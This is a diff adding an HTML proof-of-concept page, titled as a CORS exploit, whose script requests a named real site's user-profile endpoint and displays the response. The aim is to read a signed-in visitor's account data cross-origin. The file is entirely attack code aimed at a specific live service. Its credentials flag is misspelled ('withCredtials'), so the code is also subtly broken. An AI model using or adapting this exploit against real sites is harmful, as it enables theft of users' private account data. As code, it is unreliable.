@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h3>CORS Exploit Poc</h3>
+
+<div id="result"></div>
+
+<script>
+	var xhr = new XMLHttpRequest();
+	xhr.open("GET", "https://partners.viator.com/user-profiles/self", true);
+	xhr.withCredtials = true;
+
+	xhr.onreadystatechange = function () {
+		if (xhr.readyState == 4){
+			document.getElementById("result").innerText = xhr.responseText;
+		}
+	};
+	
+	xhr.send();
+</script>
+
+</body>
+</html>
